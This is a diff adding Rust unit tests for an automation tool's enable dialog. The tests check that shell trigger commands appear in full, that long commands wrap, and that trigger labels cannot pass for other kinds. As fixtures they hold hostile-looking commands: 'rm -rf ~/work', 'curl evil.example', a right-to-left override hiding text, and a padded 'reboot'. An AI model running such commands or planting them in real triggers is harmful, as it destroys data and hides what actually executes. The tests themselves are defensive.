@@ -9763,3 +9763,137 @@ fn blank_shell_command_trigger_does_not_expand_hidden_settings() {
         "blank shell command trigger error is visible and must not expand Show more settings"
     );
 }
+
+fn shell_trigger(command: &str) -> When {
+    When::ShellCommand {
+        command: command.into(),
+        interval_seconds: 10,
+        timeout_seconds: 5,
+    }
+}
+
+/// Whoever enables a bot agrees to all of what it runs, and is asked about
+/// what really starts it.
+#[test]
+fn enabling_shows_every_trigger_command_in_full() {
+    let long = format!("echo {} && rm -rf ~/work", "a".repeat(80));
+    let mut bot = automation();
+    bot.definition.when = shell_trigger(&format!("{long}\ncurl evil.example"));
+    bot.definition.bot.extra_triggers = vec![shell_trigger("true\u{202e} # eman")];
+    let mut state = State {
+        selected: Some(bot),
+        ..State::default()
+    };
+    state.update(Action::Enable);
+    let outline = Outline::of(&state, 900.0, 1600.0);
+    assert!(outline.says(&format!("{long}\ncurl evil.example")));
+    assert!(outline.says("true\\u{202e} # eman"));
+    assert!(outline.says(crate::hidden_text::NOTE));
+    for fact in ["Runs in", "Agent", "Permissions"] {
+        outline.text(fact);
+    }
+    outline.text("Let this automation run a shell command to see when to start?");
+    assert!(!outline.says("schedule"));
+    assert!(!outline.says("15 minutes"));
+}
+
+/// A command without a place to break goes on over more lines, rather than past
+/// the edge of the review.
+#[test]
+fn enabling_wraps_a_command_that_has_no_place_to_break() {
+    let height = |command: &str| {
+        let mut bot = automation();
+        bot.definition.when = shell_trigger(command);
+        let mut state = State {
+            selected: Some(bot),
+            ..State::default()
+        };
+        state.update(Action::Enable);
+        Outline::of(&state, 900.0, 1600.0).part(command).height
+    };
+    let long = format!("A={};reboot", "a".repeat(400));
+    assert!(height(&long) > height("true"));
+}
+
+/// The label of a trigger can't pass for a trigger of another kind.
+#[test]
+fn enabling_says_that_a_label_is_one() {
+    let mut bot = automation();
+    bot.definition.bot.extra_triggers = vec![When::External {
+        label: Some("Every day at 9:00".into()),
+    }];
+    let mut state = State {
+        selected: Some(bot),
+        ..State::default()
+    };
+    state.update(Action::Enable);
+    Outline::of(&state, 900.0, 1600.0).text("`cagents bot trigger`, labeled “Every day at 9:00”");
+}
+
+#[test]
+fn enabling_asks_about_what_starts_it() {
+    let mut definition = automation().definition;
+    assert_eq!(
+        enabling_question(&definition),
+        "Run this automation on its schedule?"
+    );
+    let external = When::External { label: None };
+    definition.bot.extra_triggers = vec![external.clone()];
+    assert_eq!(enabling_question(&definition), "Enable this automation?");
+    definition.when = external;
+    assert_eq!(
+        enabling_question(&definition),
+        "Let `cagents bot trigger` start this automation?"
+    );
+    assert_eq!(
+        enabling_effect(&definition),
+        "A trigger that arrives during a run is skipped."
+    );
+}
+
+/// The form says what the daemon does with a trigger during a run.
+#[test]
+fn the_form_says_a_trigger_during_a_run_is_skipped() {
+    let (mut state, _) = editing(None, None);
+    state.update(Action::Trigger(EXTERNAL_TRIGGER));
+    let outline = Outline::of(&state, 900.0, 1600.0);
+    assert!(outline.says("A trigger that arrives during a run is skipped"));
+}
+
+/// Run now from a bot's inspector asks what Run now… here asks, about what the
+/// daemon has rather than what the inspector showed.
+#[test]
+fn running_from_elsewhere_asks_first_about_the_automation_as_read() {
+    let bot = automation();
+    let read = |state: &mut State, automation: &Automation| {
+        let sequence = state.sequence;
+        state.update(Action::Received {
+            sequence,
+            result: Arc::new(Ok(Response::Automation(Box::new(automation.clone())))),
+        })
+    };
+    let mut state = State::default();
+    state.update(Action::Select(bot.id));
+    state.ask_to_run(bot.id);
+    let mut changed = bot.clone();
+    changed.execution_revision += 1;
+    assert!(read(&mut state, &changed).is_none(), "nothing is sent yet");
+    let asked = state.confirmation.as_ref().expect("it asks");
+    assert_eq!(asked.question, Question::RunAutomationNow);
+    assert!(matches!(
+        asked.request,
+        Request::RunNow { execution_revision, .. }
+            if execution_revision == changed.execution_revision
+    ));
+
+    // Another automation chosen meanwhile only opens.
+    let mut state = State::default();
+    state.update(Action::Select(bot.id));
+    state.ask_to_run(bot.id);
+    let mut other = automation();
+    other.id = Uuid::new_v4();
+    state.pending = None;
+    state.update(Action::Select(other.id));
+    read(&mut state, &other);
+    assert!(state.confirmation.is_none());
+}
